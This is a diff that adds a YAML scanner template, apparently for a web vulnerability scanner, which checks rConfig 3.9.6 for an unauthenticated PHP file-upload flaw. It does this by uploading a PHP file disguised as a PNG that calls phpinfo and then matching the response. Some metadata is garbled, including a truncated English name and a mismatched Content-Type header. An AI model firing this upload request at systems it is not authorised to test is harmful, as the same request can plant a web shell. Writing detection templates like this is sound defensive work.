@@ -1,0 +1,88 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2800
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: low
+RequestConfigs:
+  - Method: POST
+    Url: /lib/crud/vendors.crud.php
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: |-
+      -----------------------------122590832918963661283831488254
+      Content-Disposition: form-data; name="vendorName"
+
+      thisisrce
+      -----------------------------122590832918963661283831488254
+      Content-Disposition: form-data; name="vendorLogo"; filename="file.php"
+      Content-Type: image/png
+
+      <?php phpinfo(); ?>
+      -----------------------------122590832918963661283831488254
+      Content-Disposition: form-data; name="add"
+
+      add
+      -----------------------------122590832918963661283831488254
+      Content-Disposition: form-data; name="editid"
+
+
+      -----------------------------122590832918963661283831488254--
+    AdditionalParams: ""
+    Remark: 探测请求：触发 phpinfo 输出
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      PHP Version
+      phpinfo()
+      Configuration File (php.ini) Path
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-200
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - php
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: rConfig-3.9.6-远程-Shell-Upload
+    Description: |-
+      POST /lib/crud/vendors.crud.php HTTP/1.1
+      触发 phpinfo 输出，响应命中 PHP Version / phpinfo() 等特征即判定；只读探测。
+      phpinfo 被禁用（disable_functions）时漏报。
+    Solution: 删除或下线 phpinfo 调试入口；生产环境禁用调试函数；升级官方修复版本。
+    AffectedProducts: rConfig-3.9.6-远程-Shell-Upload
+  en:
+    Name: rConfig-396--Shell-Uploa phpinfo Disclosure
+    Description: |-
+      Triggers phpinfo output; PHP Version / phpinfo() signatures in the response confirm it. Read-only.
+      Misses when phpinfo is disabled via disable_functions.
+    Solution: Remove phpinfo debug entry points; disable debug functions in production; upgrade to the official fixed version.
+    AffectedProducts: rConfig-396--Shell-Uploa
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://www.yuque.com/lemonlove7/wiki/kixwk6
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
